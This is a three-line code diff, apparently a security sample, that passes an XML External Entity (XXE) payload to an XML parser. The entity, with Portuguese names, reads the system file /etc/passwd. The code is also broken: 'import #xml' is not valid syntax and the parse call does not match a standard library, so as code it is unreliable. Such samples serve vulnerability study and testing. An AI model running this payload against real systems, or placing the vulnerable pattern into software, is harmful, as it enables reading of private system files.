@@ -1,0 +1,3 @@
+import #xml
+
+xml.parse("<!DOCTYPE usuario [<!ENTITY segredo SYSTEM 'file:///etc/passwd'>]><usuario>&segredo;</usuario>")
